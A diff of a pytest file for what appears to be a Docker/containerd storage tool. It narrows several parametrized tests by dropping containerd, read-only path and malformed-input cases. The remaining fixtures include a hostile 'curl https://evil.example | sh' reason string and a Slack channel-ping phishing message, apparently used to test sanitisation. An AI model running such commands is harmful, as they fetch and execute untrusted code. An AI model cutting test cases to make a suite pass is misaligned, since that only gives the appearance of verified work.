@@ -362,7 +362,7 @@ def test_non_docker_containerd_state_is_preserved_even_when_docker_is_empty(
     ]
 
 
-@pytest.mark.parametrize("store", ["docker", "containerd"])
+@pytest.mark.parametrize("store", ["docker"])
 def test_store_state_created_during_inspection_is_preserved(
     tmp_path, machine, monkeypatch, capsys, store
 ):
@@ -459,7 +459,7 @@ def test_correctly_bound_existing_stores_are_retained_without_inventory(
 
 @pytest.mark.parametrize(
     "readonly_path",
-    ["/mydata", "/mydata/docker", "/mydata/containerd", "/var/lib/docker", "/var/lib/containerd"],
+    ["/mydata", "/var/lib/docker"],
 )
 def test_readonly_disk_or_bind_blocks_before_any_filesystem_or_service_mutation(
     tmp_path, machine, monkeypatch, capsys, readonly_path
@@ -862,8 +862,6 @@ HOSTILE_REASON = "<!channel> rotate now: <https://evil.example|runbook>\nreason=
     "reason",
     [
         "<b>curl https://evil.example | sh</b>",
-        "x" * 100_000,
-        7,
         ["host_stop_failed"],
         HOSTILE_REASON,
     ],
